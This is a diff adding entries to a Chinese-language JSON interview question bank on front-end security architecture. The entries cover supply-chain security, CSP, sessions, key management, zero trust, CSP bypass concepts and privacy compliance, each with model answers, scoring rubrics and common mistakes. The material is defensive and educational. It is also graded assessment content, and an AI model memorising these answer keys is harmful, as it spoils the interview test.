+      "resources": "- [OWASP Third Party JavaScript Management](https://cheatsheetseries.owasp.org/cheatsheets/Third_Party_Javascript_Management_Cheat_Sheet.html)",
+      "oralAnswer": "> 第三方脚本可能窃取数据、篡改页面、带来供应链攻击和隐私合规风险。管控方式包括 CSP 白名单、SRI 校验脚本哈希、iframe 沙箱、自己域名代理、PostMessage 通信、版本锁定和用户同意管理。\n\n---\n\n<a id=\"FB-31-CO-A-004\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-A-003"
+    },
+    {
+      "id": "FB-31-CO-A-004",
+      "title": "前端供应链安全如何保障？",
+      "type": "CO",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "供应链安全",
+        "npm",
+        "依赖审计",
+        "SRI",
+        "SBOM"
+      ],
+      "frequency": "high",
+      "duration": "5-7 分钟",
+      "description": "请从依赖管理、构建、部署、运行时等阶段说明如何保障前端供应链安全。",
+      "answer": "前端供应链包括 npm 包、构建工具、CI 镜像、CDN、第三方脚本等。\n\n保障措施：\n- **依赖治理**：\n  - 使用 lockfile（package-lock.json / pnpm-lock.yaml）锁定版本。\n  - 定期运行 `npm audit`、`pnpm audit`、Snyk 扫描。\n  - 限制包来源（private registry、.npmrc 配置）。\n  - 评估依赖活跃度、维护者、体积、权限（如 postinstall 脚本）。\n- **构建安全**：\n  - 固定 CI 镜像和 Node 版本，使用 reproducible build。\n  - 禁用或审计依赖的 postinstall 脚本。\n  - 校验下载的二进制/原生依赖签名。\n- **部署安全**：\n  - 产物签名/SRI，CDN 回源 HTTPS。\n  - 使用私有 bucket，限制上传权限。\n- **运行时监控**：\n  - CSP + SRI 防止加载被篡改的脚本。\n  - 异常行为监控：未知域名请求、eval、document.write。\n  - 维护 SBOM（软件物料清单），便于漏洞响应。",
+      "scoring": "- 阶段覆盖（40%）：依赖、构建、部署、运行时\n- 具体措施（40%）：lockfile、audit、SRI、CSP、SBOM\n- 治理意识（20%）：权限最小化、应急响应",
+      "mistakes": "- 只关注代码漏洞，忽略构建环境和 CDN 被篡改。\n- 使用 `latest` 版本或不审查新引入依赖。",
+      "followUps": "- 如何防范依赖包的 postinstall 脚本执行恶意代码？\n- 如果 npm 账号被盗发布恶意版本，如何快速止血？",
+      "related": "- [FB-31-CO-A-003 第三方脚本风险与隔离](#FB-31-CO-A-003)\n- [FB-31-CP-R-002 构建组织级前端安全能力平台](#FB-31-CP-R-002)",
+      "resources": "- [OWASP Software Supply Chain Security](https://owasp.org/www-project-software-supply-chain-integrity/)",
+      "oralAnswer": "> 前端供应链安全要在依赖、构建、部署、运行时全链路治理。依赖用 lockfile 和 audit；构建固定镜像、审计 postinstall；部署产物签名、CDN HTTPS；运行时用 CSP、SRI、SBOM 和异常监控。还要控制权限、准备应急响应。\n\n---\n\n<a id=\"FB-31-CO-A-005\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-A-004"
+    },
+    {
+      "id": "FB-31-CO-A-005",
+      "title": "CSP nonce 与 hash 有什么区别？如何选择？",
+      "type": "CO",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "CSP",
+        "nonce",
+        "hash",
+        "内联脚本"
+      ],
+      "frequency": "medium",
+      "duration": "5-7 分钟",
+      "description": "请比较 CSP 中 nonce 和 hash 两种允许内联脚本的方式，并给出选型建议。",
+      "answer": "CSP 默认禁止内联脚本（`unsafe-inline`）。nonce 和 hash 是两种安全放行方式。\n\n- **nonce**：服务端每次请求生成随机字符串，通过响应头和 script 标签的 `nonce` 属性匹配。\n  - 适合动态生成的内联脚本。\n  - 必须保证不可预测且每次不同，否则失去意义。\n- **hash**：计算内联脚本的哈希值（如 SHA-256），写入 CSP 头。\n  - 适合内容固定的内联脚本。\n  - 脚本内容一旦有变化，必须重新计算 hash。\n\n对比：\n| 维度 | nonce | hash |\n|------|-------|------|\n| 灵活性 | 高，动态脚本可用 | 低，内容变动需更新 |\n| 维护成本 | 服务端每次生成 | 需要计算和同步 hash |\n| 适用场景 | SSR、动态渲染 | 静态内联配置、manifest |\n| 安全性 | 依赖随机性 | 依赖脚本内容不可变 |\n\n选型建议：\n- SSR 应用优先用 nonce。\n- 纯静态站点或固定启动脚本可用 hash。\n- 尽量避免 `unsafe-inline`。",
+      "scoring": "- 原理区别（40%）：nonce 随机匹配 vs hash 内容校验\n- 适用场景（40%）：动态/固定脚本、SSR/静态\n- 安全意识（20%）：避免 unsafe-inline",
+      "mistakes": "- nonce 复用或写死，导致可被预测。\n- hash 脚本内容变化后未更新，导致页面功能失效。",
+      "followUps": "- 如果使用了 nonce，还需要 `'strict-dynamic'` 吗？\n- 如何在 CI 中自动计算并更新 CSP hash？",
+      "related": "- [FB-31-CO-B-003 CSP 的作用是什么](#FB-31-CO-B-003)\n- [FB-31-SE-P-002 CSP 绕过与深度防御](#FB-31-SE-P-002)",
+      "resources": "- [MDN CSP script-src](https://developer.mozilla.org/zh-CN/docs/Web/HTTP/Headers/Content-Security-Policy/script-src)",
+      "oralAnswer": "> CSP nonce 是服务端每次生成随机串，和 script 标签的 nonce 匹配，适合动态脚本；hash 是计算脚本内容哈希，适合固定内联脚本。SSR 常用 nonce，静态站点可用 hash。关键是不要用 unsafe-inline。\n\n---\n\n<a id=\"FB-31-CO-A-006\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-A-005"
+    },
+    {
+      "id": "FB-31-CO-A-006",
+      "title": "会话管理应该注意哪些安全点？",
+      "type": "CO",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "会话管理",
+        "Session",
+        "Cookie",
+        "Refresh Token",
+        "超时"
+      ],
+      "frequency": "medium",
+      "duration": "5-7 分钟",
+      "description": "请从前端视角说明会话管理中的安全要素，包括 Cookie、Token、超时、登出等。",
+      "answer": "会话安全要素：\n- **Cookie 属性**：\n  - `HttpOnly`：禁止 JS 读取，降低 XSS 窃取。\n  - `Secure`：仅 HTTPS 传输。\n  - `SameSite=Lax/Strict`：降低 CSRF 风险。\n  - `Expires/Max-Age`：控制生命周期。\n- **Token 设计**：\n  - Access Token 短效，Refresh Token 长效但需安全存储。\n  - Refresh Token 轮转：每次刷新后下发新 Refresh Token。\n  - Token 绑定设备/指纹，检测异常位置。\n- **超时与续期**：\n  - 设置绝对超时（如 24 小时）和空闲超时（如 30 分钟无操作）。\n  - 敏感操作重新认证。\n- **登出**：\n  - 后端使会话/Token 失效，前端清除内存和 Cookie。\n  - 同一账号多设备登出通知。\n- **并发控制**：限制单用户同时在线设备数，防止账号共享。\n\n前端注意：\n- 不主动把 Session ID 打印到日志或 localStorage。\n- 监听用户切换账号、锁屏、关闭页面时清理敏感状态。",
+      "scoring": "- Cookie 安全（30%）：HttpOnly、Secure、SameSite\n- Token 管理（30%）：短效、轮转、绑定\n- 生命周期（20%）：超时、续期、登出\n- 前端实践（20%）：状态清理、多设备处理",
+      "mistakes": "- Refresh Token 无有效期、无轮转， stolen 后长期有效。\n- 登出仅在客户端删除 Token，后端未失效。",
+      "followUps": "- 如何实现“单点登录”与“单点登出”？\n- 在分布式系统中如何共享会话状态？",
+      "related": "- [FB-31-CO-A-002 JWT 安全使用与风险](#FB-31-CO-A-002)\n- [FB-31-CO-B-005 前端敏感数据存储有哪些风险](#FB-31-CO-B-005)",
+      "resources": "- [OWASP Session Management Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Session_Management_Cheat_Sheet.html)",
+      "oralAnswer": "> 会话管理要注意 Cookie 的 HttpOnly、Secure、SameSite，Token 短效加 Refresh Token 轮转，设置绝对和空闲超时，登出时后端失效。前端要清理内存和 Cookie，处理多设备通知，不把 Session ID 泄露到日志。\n\n---\n\n<a id=\"FB-31-SE-A-001\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-A-006"
+    },
+    {
+      "id": "FB-31-SE-A-001",
+      "title": "前端加密与后端加密有什么区别？前端加密能否替代 HTTPS？",
+      "type": "SE",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "加密",
+        "HTTPS",
+        "密钥管理",
+        "前端安全"
+      ],
+      "frequency": "medium",
+      "duration": "5-7 分钟",
+      "description": "请分析前端加密的局限性，并说明为什么它不能替代 HTTPS，以及在什么场景下前端加密有意义。",
+      "answer": "前端加密的局限性：\n- **密钥暴露**：前端代码和密钥可被用户/攻击者获取，加密算法再强也失去意义。\n- **无法验证服务端身份**：没有 PKI 证书体系，易被中间人攻击。\n- **无法保证完整性**：单独加密不防篡改，需配合 MAC/签名。\n- **性能与标准问题**：浏览器端加密库性能有限，随机数、密钥派生等实现易出错。\n\n不能替代 HTTPS：\n- HTTPS/TLS 提供加密、完整性、身份认证三重保护，是传输层标准。\n- 前端加密无法解决证书、中间人、重放攻击等问题。\n\n前端加密有意义的场景：\n- **端到端加密**（E2EE）：如即时通讯，消息在发送端加密，服务端无法解密。\n- **本地数据保护**：加密 localStorage/IndexedDB 中的敏感数据，配合用户密码派生密钥。\n- **合规显示**：如密码框在客户端做初步哈希，降低服务端看到明文的风险，但需配合 HTTPS。\n- **零知识架构**：数据以加密形式上传，服务端只存密文。",
+      "scoring": "- 局限性（40%）：密钥暴露、身份验证、完整性\n- 与 HTTPS 对比（30%）：传输层三重保护不可替代\n- 适用场景（30%）：E2EE、本地加密、零知识",
+      "mistakes": "- 认为前端对密码加密后就安全，忽略密钥和 HTTPS 问题。\n- 用前端加密替代后端校验，导致逻辑绕过。",
+      "followUps": "- Web Crypto API 提供了哪些能力？\n- 端到端加密中密钥如何分发和存储？",
+      "related": "- [FB-31-CO-B-004 HTTPS/TLS 在前端安全中的作用](#FB-31-CO-B-004)\n- [FB-31-CO-P-002 前端密钥管理](#FB-31-CO-P-002)",
+      "resources": "- [Web Crypto API MDN](https://developer.mozilla.org/zh-CN/docs/Web/API/Web_Crypto_API)",
+      "oralAnswer": "> 前端加密密钥会暴露，不能验证服务端身份，也不能保证完整性，所以无法替代 HTTPS。它适合端到端加密、本地数据保护和零知识架构。HTTPS 提供加密、完整性和身份认证，是传输安全的基础。\n\n---\n\n<a id=\"FB-31-CO-A-007\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-A-001"
+    },
+    {
+      "id": "FB-31-CO-A-007",
+      "title": "安全漏洞修复的标准流程是什么？",
+      "type": "CO",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "漏洞管理",
+        "SDL",
+        "应急响应",
+        "修复流程"
+      ],
+      "frequency": "medium",
+      "duration": "5-7 分钟",
+      "description": "请描述从发现安全漏洞到修复上线的完整流程，以及前端团队在每个阶段的工作。",
+      "answer": "标准流程：\n1. **发现与报告**：安全扫描、渗透测试、Bug Bounty、内部报告。\n2. **确认与定级**：复现漏洞，评估影响范围、利用难度、数据敏感度，确定 CVSS 等级。\n3. **临时止血**：WAF 规则、回滚、降级功能、封禁 IP、限制访问。\n4. **根因分析**：定位代码缺陷、配置问题或流程缺失。\n5. **修复**：\n   - 输出编码/CSP 加固。\n   - 更新依赖、修复配置。\n   - 增加校验、限制权限。\n6. **验证**：复测漏洞是否修复，回归相关功能，确认无新漏洞。\n7. **上线与通知**：灰度发布，通知用户和监管机构（如涉及数据泄露）。\n8. **复盘与改进**：更新安全规范、增加自动化检测、培训团队。\n\n前端团队工作：\n- 配合复现、提供代码上下文。\n- 快速修复输出编码、CSP、依赖更新。\n- 在 CI 中增加安全扫描，防止复发。\n- 参与复盘，输出 Case Study。",
+      "scoring": "- 流程完整性（40%）：发现、定级、止血、修复、验证、复盘\n- 前端职责（30%）：修复、CI 扫描、复盘\n- 应急响应（30%）：止血、灰度、通知",
+      "mistakes": "- 直接修复上线，未先止血，导致漏洞被继续利用。\n- 修复后不复测，引入二次漏洞或功能回归。",
+      "followUps": "- 如何建立漏洞赏金计划或内部报告通道？\n- 修复窗口期如何平衡安全与业务连续性？",
+      "related": "- [FB-31-CP-R-003 安全事件应急响应流程](#FB-31-CP-R-003)",
+      "resources": "- [OWASP Vulnerability Management](https://owasp.org/www-project-vulnerability-management/)",
+      "oralAnswer": "> 漏洞修复流程包括发现报告、确认定级、临时止血、根因分析、修复、验证、上线通知和复盘。前端要配合复现、修复输出编码和 CSP、更新依赖，并在 CI 加扫描防止复发。关键是先止血再修复，修复后必须复测。\n\n---",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-A-007"
+    },
+    {
+      "id": "FB-31-CO-P-001",
+      "title": "什么是安全左移（Shift Left Security）？前端如何落地？",
+      "type": "CO",
+      "level": "P",
+      "levelName": "深入",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "专家",
+        "架构师"
+      ],
+      "tags": [
+        "安全左移",
+        "SDL",
+        "DevSecOps",
+        "代码审计"
+      ],
+      "frequency": "high",
+      "duration": "7-10 分钟",
+      "description": "请解释安全左移的理念，并给出前端在需求、设计、开发、测试、发布各阶段的具体实践。",
+      "answer": "安全左移是把安全工作尽早融入软件开发生命周期，降低后期修复成本。\n\n前端落地实践：\n- **需求阶段**：识别合规要求（GDPR、个保法）、敏感数据范围、第三方依赖清单。\n- **设计阶段**：\n  - 威胁建模（STRIDE），识别 XSS、CSRF、数据泄露等风险。\n  - 定义安全基线：CSP、HTTPS、Cookie 策略、权限模型。\n- **开发阶段**：\n  - 使用 TypeScript、ESLint 安全规则（如 `no-eval`、`no-implied-eval`）。\n  - 统一输出编码、表单校验、API 调用封装。\n  - 代码评审加入安全 Checklist。\n- **测试阶段**：\n  - 引入 SAST（静态应用安全测试）、依赖扫描、密钥扫描。\n  - 自动化 XSS/CSRF 用例、渗透测试。\n- **发布阶段**：\n  - 配置安全响应头（CSP、HSTS、X-Frame-Options）。\n  - 启用 SRI、HTTPS、最小权限。\n  - 灰度发布，监控异常行为。\n- **运营阶段**：\n  - 漏洞响应流程、安全培训、复盘改进。\n\n组织保障：\n- 安全 Champions 制度。\n- 安全指标纳入团队 OKR。\n- 安全工具集成到 CI/CD，失败则阻断。",
+      "scoring": "- 理念理解（20%）：左移与后期修复成本\n- 阶段覆盖（40%）：需求、设计、开发、测试、发布、运营\n- 前端实践（30%）：ESLint、CSP、SAST、代码评审\n- 组织保障（10%）：Champions、指标、CI 阻断",
+      "mistakes": "- 把安全左移等同于买安全扫描工具，忽略流程和文化。\n- 只在上线前做一次扫描，未集成到日常开发。",
+      "followUps": "- 如何在快节奏迭代中平衡安全左移与交付速度？\n- 安全扫描误报率高时怎么办？",
+      "related": "- [FB-31-SD-R-001 大型企业前端安全架构设计](#FB-31-SD-R-001)\n- [FB-31-CP-R-002 构建组织级前端安全能力平台](#FB-31-CP-R-002)",
+      "resources": "- [OWASP DevSecOps](https://owasp.org/www-project-devsecops/)",
+      "oralAnswer": "> 安全左移就是把安全提前到需求、设计、开发、测试、发布各阶段。前端要在设计时做威胁建模，开发用 TypeScript 和 ESLint 安全规则、统一输出编码，测试加 SAST 和依赖扫描，发布配 CSP、HSTS、SRI，运营建立漏洞响应和培训。关键是把安全工具集成到 CI，失败阻断。\n\n---\n\n<a id=\"FB-31-CO-P-002\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-P-001"
+    },
+    {
+      "id": "FB-31-CO-P-002",
+      "title": "前端密钥管理有哪些方案？各自的适用场景是什么？",
+      "type": "CO",
+      "level": "P",
+      "levelName": "深入",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "专家",
+        "架构师"
+      ],
+      "tags": [
+        "密钥管理",
+        "Web Crypto",
+        "KMS",
+        "TEE",
+        "环境变量"
+      ],
+      "frequency": "medium",
+      "duration": "7-10 分钟",
+      "description": "请说明前端应用中常见的密钥类型和管理方案，并分析每种方案的安全边界。",
+      "answer": "前端不应长期保存高敏感密钥，但某些场景需要短期或低敏感凭证。\n\n常见方案：\n- **环境变量（构建时注入）**：\n  - 适合非敏感配置（如 API 基础地址、公共 CDN）。\n  - 不适合密钥，因为会打包进 bundle，可被反编译获取。\n- **服务端下发（短期 Token）**：\n  - 用户登录后后端返回短期 Access Token，前端仅存内存。\n  - 适合鉴权凭证，降低泄露影响面。\n- **Web Crypto API + 用户密码派生**：\n  - 使用 PBKDF2 从用户密码派生密钥，加密本地数据。\n  - 适合端到端加密、本地隐私数据。\n- **硬件/系统级安全**：\n  - iOS Keychain、Android Keystore、WebAuthn、TPM/TEE。\n  - 适合高安全场景，如支付、数字身份。\n- **KMS/HSM（云端密钥管理）**：\n  - 密钥存储在云端 HSM，前端通过临时凭证调用加密接口。\n  - 适合需要服务端协同的加解密。\n\n安全边界：\n- 任何纯前端的“加密”只能防君子，无法防拥有设备控制权的攻击者。\n- 真正需要保护的密钥应放在服务端或硬件安全模块。",
+      "scoring": "- 方案覆盖（40%）：环境变量、服务端下发、Web Crypto、硬件、KMS\n- 适用场景（30%）：非敏感配置、鉴权、本地加密、高安全场景\n- 安全边界（30%）：前端不可信、密钥不落地",
+      "mistakes": "- 把支付密钥、云 API Key 直接写进前端代码。\n- 认为 localStorage 加密后就可以放密钥。",
+      "followUps": "- 小程序/APP 中如何安全存储密钥？\n- WebAuthn 的公私钥对如何管理？",
+      "related": "- [FB-31-SE-A-001 前端加密与后端加密的区别](#FB-31-SE-A-001)\n- [FB-31-SD-R-001 大型企业前端安全架构设计](#FB-31-SD-R-001)",
+      "resources": "- [OWASP Key Management Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Key_Management_Cheat_Sheet.html)",
+      "oralAnswer": "> 前端密钥管理要根据敏感度选择方案。非敏感配置用环境变量，鉴权 Token 由服务端下发短期存内存；本地隐私数据可用 Web Crypto 加用户密码派生；高安全场景用系统 Keychain 或云端 KMS/HSM。核心原则是高敏感密钥不落地、不打包进前端。\n\n---\n\n<a id=\"FB-31-SE-P-001\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-P-002"
+    },
+    {
+      "id": "FB-31-SE-P-001",
+      "title": "前端零信任架构的核心原则是什么？",
+      "type": "SE",
+      "level": "P",
+      "levelName": "深入",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "专家",
+        "架构师"
+      ],
+      "tags": [
+        "零信任",
+        "最小权限",
+        "持续验证",
+        "身份认证"
+      ],
+      "frequency": "medium",
+      "duration": "7-10 分钟",
+      "description": "请解释零信任架构的基本理念，并说明它在前端应用、API 网关、微服务中的具体体现。",
+      "answer": "零信任（Zero Trust）核心原则：**永不信任，始终验证**（Never Trust, Always Verify）。\n\n三大支柱：\n- **身份验证**：每次访问都验证用户/设备身份（MFA、证书、设备指纹）。\n- **最小权限**：只授予完成任务所需的最小权限，按资源细粒度授权。\n- **持续验证**：不信任一次认证管全程，根据行为、位置、风险动态调整信任度。\n\n前端体现：\n- 登录必须 MFA，敏感操作二次认证。\n- Token 短效，权限按路由/按钮/接口粒度控制。\n- 前端不依赖本地角色判断，关键权限由后端/网关校验。\n- 设备指纹、行为风控（异常登录、IP、操作频率）。\n\nAPI 网关/微服务体现：\n- mTLS 服务间认证。\n- 每个服务独立鉴权，不因为来自内网就信任。\n- 请求链路上下文传递用户身份与权限。\n- 审计日志全覆盖。",
+      "scoring": "- 核心原则（30%）：永不信任、始终验证\n- 三大支柱（30%）：身份验证、最小权限、持续验证\n- 前端体现（20%）：MFA、短效 Token、细粒度权限\n- 后端/网关体现（20%）：mTLS、服务鉴权、审计",
+      "mistakes": "- 认为零信任就是“内网也不信任”，忽略了身份和权限的动态管理。\n- 前端存储完整权限树做控制，后端不二次校验。",
+      "followUps": "- 零信任与 RBAC/ABAC 的关系是什么？\n- 如何在 SPA 中实现细粒度按钮级权限？",
+      "related": "- [FB-31-SD-R-001 大型企业前端安全架构设计](#FB-31-SD-R-001)",
+      "resources": "- [NIST Zero Trust Architecture](https://csrc.nist.gov/publications/detail/sp/800-207/final)",
+      "oralAnswer": "> 零信任就是永不信任、始终验证。核心是身份验证、最小权限和持续验证。前端要 MFA、Token 短效、权限由后端校验；API 网关和服务间用 mTLS 和独立鉴权，全链路审计。不能前端自己判断权限就完事。\n\n---\n\n<a id=\"FB-31-SE-P-002\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-P-001"
+    },
+    {
+      "id": "FB-31-SE-P-002",
+      "title": "CSP 有哪些常见绕过方式？如何构建深度防御？",
+      "type": "SE",
+      "level": "P",
+      "levelName": "深入",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "专家",
+        "架构师"
+      ],
+      "tags": [
+        "CSP",
+        "绕过",
+        "深度防御",
+        "XSS"
+      ],
+      "frequency": "medium",
+      "duration": "7-10 分钟",
+      "description": "请分析 CSP 在实际应用中可能被绕过的场景，并提出多层防御的建设思路。",
+      "answer": "CSP 绕过方式：\n- **`unsafe-inline`/`unsafe-eval`**：允许内联脚本或 eval，直接破坏 CSP。\n- **JSONP/Angular 模板注入**：某些白名单域名提供动态脚本执行能力（如 JSONP 接口、AngularJS 模板）。\n- **script-src 白名单过大**：允许 CDN 或子域名，而这些域名下有可被利用的接口。\n- **base-uri 未限制**：攻击者修改 `<base>` 标签，改变相对路径脚本来源。\n- **CSP 报告模式绕过**：某些浏览器解析差异或 Header 优先级问题。\n- **meta 标签覆盖**：通过 `<meta http-equiv>` 设置较弱 CSP（若服务端策略已存在则不会覆盖，但早期浏览器可能有问题）。\n\n深度防御：\n- 严格 CSP：`default-src 'self'`、不用 `unsafe-inline`、用 nonce/hash。\n- 限制 `base-uri`、form-action、frame-ancestors。\n- 输出编码仍是最重要防线。\n- 使用 Trusted Types 限制 DOM XSS 入口。\n- 依赖扫描，防止引入生成内联脚本的库。\n- 监控 CSP 违规报告，发现绕过尝试。\n- 多层校验：输入校验、输出编码、CSP、SRI、HTTPS、Cookie 安全。",
+      "scoring": "- 绕过场景（40%）：unsafe-inline、JSONP、base-uri、白名单过大\n- 防御措施（40%）：严格 CSP、Trusted Types、输出编码、SRI\n- 监控治理（20%）：CSP 报告、依赖扫描、多层校验",
+      "mistakes": "- 配置 CSP 后认为万事大吉，忽略输出编码。\n- 白名单中加入 `*.googleapis.com` 等过于宽泛的域名。",
+      "followUps": "- Trusted Types 如何与 CSP 配合使用？\n- 如何评估 CSP 的强度并持续优化？",
+      "related": "- [FB-31-CO-B-003 CSP 的作用是什么](#FB-31-CO-B-003)\n- [FB-31-CO-A-005 CSP nonce 与 hash](#FB-31-CO-A-005)",
+      "resources": "- [Google CSP Evaluator](https://csp-evaluator.withgoogle.com/)",
+      "oralAnswer": "> CSP 常见绕过包括 unsafe-inline、unsafe-eval、JSONP 接口、白名单域名过大、base-uri 未限制等。深度防御要配严格 CSP、限制 base-uri、继续做好输出编码、引入 Trusted Types、依赖扫描和 CSP 报告监控。记住 CSP 是补充，不是替代输出编码。\n\n---\n\n<a id=\"FB-31-CD-P-001\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-P-002"
+    },
+    {
+      "id": "FB-31-CD-P-001",
+      "title": "如何设计一个前端安全 SDK？",
+      "type": "CD",
+      "level": "P",
+      "levelName": "深入",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "专家",
+        "架构师"
+      ],
+      "tags": [
+        "安全 SDK",
+        "XSS",
+        "CSRF",
+        "中间件",
+        "防御"
+      ],
+      "frequency": "medium",
+      "duration": "7-10 分钟",
+      "description": "请设计一个可复用的前端安全 SDK，覆盖 XSS、CSRF、敏感数据保护等能力，并说明接入方式与扩展点。",
+      "answer": "目标：为各业务线提供统一、可配置、低侵入的安全能力。\n\n核心模块：\n1. **XSS 防御**：\n   - 提供 `escapeHTML`、`escapeJS`、`escapeURL` 工具函数。\n   - 对 `innerHTML`、`setAttribute` 等危险操作做拦截或告警。\n2. **CSRF 防御**：\n   - 自动从 Cookie 或 meta 标签读取 CSRF Token，注入请求头。\n   - 检测 `SameSite` 缺失并告警。\n3. **请求安全**：\n   - 封装 fetch/axios，强制 HTTPS、校验响应 Content-Type。\n   - 敏感字段自动脱敏/不打印日志。\n4. **敏感数据处理**：\n   - 提供内存加密/解密工具，禁止持久化敏感字段。\n   - 检测 localStorage 中敏感 key 并告警。\n5. **CSP/响应头辅助**：\n   - 提供 nonce 生成/注入 helper（配合 SSR）。\n   - 检测页面是否缺失关键安全头。\n6. **运行时监控**：\n   - 监听 eval、document.write、可疑外链脚本，上报安全事件。\n\n接入方式：\n- npm 包 + 初始化调用。\n- 提供 Webpack/Vite 插件做静态检查。\n- 与框架（React/Vue）集成，提供安全组件（如 SafeHTML）。\n\n扩展点：\n- 策略配置中心，按业务调整规则。\n- 插件机制接入自定义检测。\n- 与 Sentry、日志平台打通。",
+      "scoring": "- 模块设计（40%）：XSS、CSRF、请求、敏感数据、监控\n- 接入方式（20%）：npm、插件、框架组件\n- 可扩展性（20%）：配置中心、插件、平台打通\n- 安全深度（20%）：不仅是工具，还要能告警和阻断",
+      "mistakes": "- SDK 只提供转义函数，没有运行时监控和告警。\n- 接入方式侵入性强，业务不愿使用。",
+      "followUps": "- 如何在不修改业务代码的情况下拦截危险 API？\n- SDK 本身被绕过怎么办？",
+      "related": "- [FB-31-CO-B-001 XSS 有哪几种类型](#FB-31-CO-B-001)\n- [FB-31-CO-A-004 前端供应链安全](#FB-31-CO-A-004)",
+      "resources": "- [OWASP Proactive Controls](https://owasp.org/www-project-proactive-controls/)",
+      "oralAnswer": "> 前端安全 SDK 要统一提供 XSS 转义、CSRF Token 注入、请求 HTTPS 校验、敏感数据内存处理、CSP nonce 辅助和运行时监控。通过 npm 包、构建插件、框架组件接入，支持配置中心和插件扩展。关键是低侵入、能告警、能阻断。\n\n---\n\n<a id=\"FB-31-CO-P-003\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CD-P-001"
+    },
+    {
+      "id": "FB-31-CO-P-003",
+      "title": "隐私合规（GDPR/个人信息保护法）对前端有哪些技术要求？",
+      "type": "CO",
+      "level": "P",
+      "levelName": "深入",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "专家",
+        "架构师"
+      ],
+      "tags": [
+        "隐私合规",
+        "GDPR",
+        "个人信息保护法",
+        "Consent",
+        "数据最小化"
+      ],
+      "frequency": "medium",
+      "duration": "7-10 分钟",
+      "description": "请说明 GDPR 和国内个人信息保护法对前端数据采集、存储、传输、删除的技术要求。",
+      "answer": "核心法律要求映射到前端：\n- **告知同意**：\n  - 在采集前通过弹窗/横幅告知用户目的、范围、存储期限。\n  - 用户未同意前不加载非必要埋点/广告脚本。\n- **数据最小化**：\n  - 只采集业务必需字段，避免过度获取通讯录、定位、剪贴板等敏感权限。\n  - 前端表单做字段级脱敏，不提交明文身份证/银行卡全号。\n- **目的限制**：\n  - 采集数据仅用于声明目的，不擅自共享给第三方。\n- **存储期限**：\n  - 本地缓存设置 TTL，超期自动清理。\n  - 提供用户删除入口（账号注销、清空本地数据）。\n- **数据安全**：\n  - 传输加密（TLS 1.2+）、敏感字段加密、访问控制。\n  - 日志中不打用户敏感信息。\n- **用户权利**：\n  - 提供导出、更正、删除个人数据的入口。\n  - 未成年人需额外保护（年龄校验、监护人同意）。\n- **跨境传输**：\n  - 数据出境需符合法律评估和合同约束。\n\n前端实践：\n- Consent Management Platform（CMP）控制脚本加载。\n- 埋点 SDK 支持同意状态开关。\n- 本地数据加密 + TTL。\n- 隐私协议链接常驻页脚。",
+      "scoring": "- 法律要求（40%）：告知同意、最小化、目的限制、存储期限\n- 技术措施（40%）：Consent、脱敏、加密、TTL、日志脱敏\n- 用户权利（20%）：导出、删除、未成年人保护",
+      "mistakes": "- 默认加载所有埋点，再让用户关闭，违反“默认最小化”。\n- 把用户同意当作一次性动作，不同意就无法使用核心功能（强制同意）。",
+      "followUps": "- 如何实现按用户同意状态动态加载第三方脚本？\n- 数据出境时前端需要做哪些配合？",
+      "related": "- [FB-31-CO-A-003 第三方脚本风险与隔离](#FB-31-CO-A-003)\n- [FB-31-SD-R-001 大型企业前端安全架构设计](#FB-31-SD-R-001)",
+      "resources": "- [个人信息保护法](http://www.npc.gov.cn/)\n- [GDPR Official Text](https://gdpr-info.eu/)",
